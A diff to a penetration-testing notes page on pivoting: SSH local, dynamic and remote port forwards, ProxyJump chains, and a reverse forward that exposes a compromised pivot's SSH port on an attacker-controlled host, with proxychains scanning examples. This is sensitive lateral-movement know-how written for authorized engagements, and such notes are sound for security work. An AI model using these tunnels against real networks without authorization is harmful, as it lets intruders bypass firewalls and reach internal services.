@@ -64,19 +64,52 @@ Kali prebuilt binaries: `/usr/share/ligolo-ng-common-binaries`
 
 ```bash
 # Local port forward (attacker accesses target internal service)
-ssh -N -L 0.0.0.0:4455:<INTERNAL_HOST>:445 <USERNAME>@<PIVOT>    # local forward to internal SMB
+ssh -N -L 127.0.0.1:4455:<INTERNAL_HOST>:445 <USERNAME>@<PIVOT>    # local forward to internal SMB; bind only on attacker loopback
 
 # Dynamic (SOCKS) — use with proxychains
-ssh -N -D 0.0.0.0:9999 <USERNAME>@<PIVOT>    # create local SOCKS proxy
-# proxychains.conf: socks5 <PIVOT_IP> 9999
+ssh -N -D 127.0.0.1:9999 <USERNAME>@<PIVOT>    # create local SOCKS proxy
+# proxychains.conf: socks5 127.0.0.1 9999
 
 # Remote port forward (target calls back to attacker)
 ssh -N -R 127.0.0.1:2345:<INTERNAL_HOST>:5432 <USERNAME>@<LHOST>    # expose internal PostgreSQL remotely
 
 # Remote dynamic
 ssh -N -R 9998 <USERNAME>@<LHOST>    # create remote SOCKS proxy
-# proxychains.conf: socks5 127.0.0.1 9998
+# On <LHOST> (the SSH server), proxychains.conf: socks5 127.0.0.1 9998
 ```
+
+Forwarding direction matters: `-L` opens the listener on the SSH client (here, the attacker), and the SSH server side reaches the final destination. `-R` opens the listener on the SSH server side, and the SSH client side reaches the final destination. Remote forwards normally bind to loopback; expose one to other machines only when required and authorized, with an appropriately narrow bind address and SSH server configuration.
+
+### Multi-hop SSH with ProxyJump
+
+Use `ProxyJump` when the pivot can reach the victim's SSH service:
+
+```bash
+ssh -J <PIVOT_USER>@<PIVOT> <VICTIM_USER>@<VICTIM>
+```
+
+For repeated connections, put the hop in `~/.ssh/config`:
+
+```sshconfig
+Host pivot
+    HostName <PIVOT>
+    User <PIVOT_USER>
+
+Host victim
+    HostName <VICTIM>
+    User <VICTIM_USER>
+    ProxyJump pivot
+```
+
+Then connect with `ssh victim`. The pivot must resolve and reach the victim's SSH service; authenticate to both hosts as needed. For a single non-SSH service, use a local port forward instead; for several TCP tools, use SOCKS with proxy-aware clients. Normal SOCKS proxying does not carry raw SYN or UDP scans.
+
+When the pivot host blocks inbound SSH but can make outbound SSH connections, a reverse forward can expose its local SSH service through a port on the attacker-controlled SSH server:
+
+```bash
+ssh -N -R 127.0.0.1:<ATTACKER_PORT>:127.0.0.1:22 <USERNAME>@<ATTACKER_HOST>    # run from the pivot; attacker connects to its own loopback port
+```
+
+This depends on outbound SSH being permitted and the SSH server allowing remote forwarding. A TCP relay from an allowed high port to local TCP/22 is another option when its listener can be reached. Verify the allowed path and cleanup requirements against the engagement scope before changing a host firewall.
 
 ## Socat
 
@@ -121,3 +154,5 @@ tail /etc/proxychains4.conf                                                     
 proxychains nmap -vvv -sT --top-ports=20 -Pn -n <TARGET>                                # scan through proxychains
 proxychains smbclient -p 4455 //<TARGET>/<SHARE> -U <USERNAME> --password=<PASSWORD>    # access SMB through proxychains
 ```
+
+See [Metasploit](Metasploit.md) for Meterpreter `portfwd` (one TCP service) and `autoroute` (subnet routing) syntax. The port-forward listener is on the Metasploit side; route and service reachability through the session before expanding enumeration.
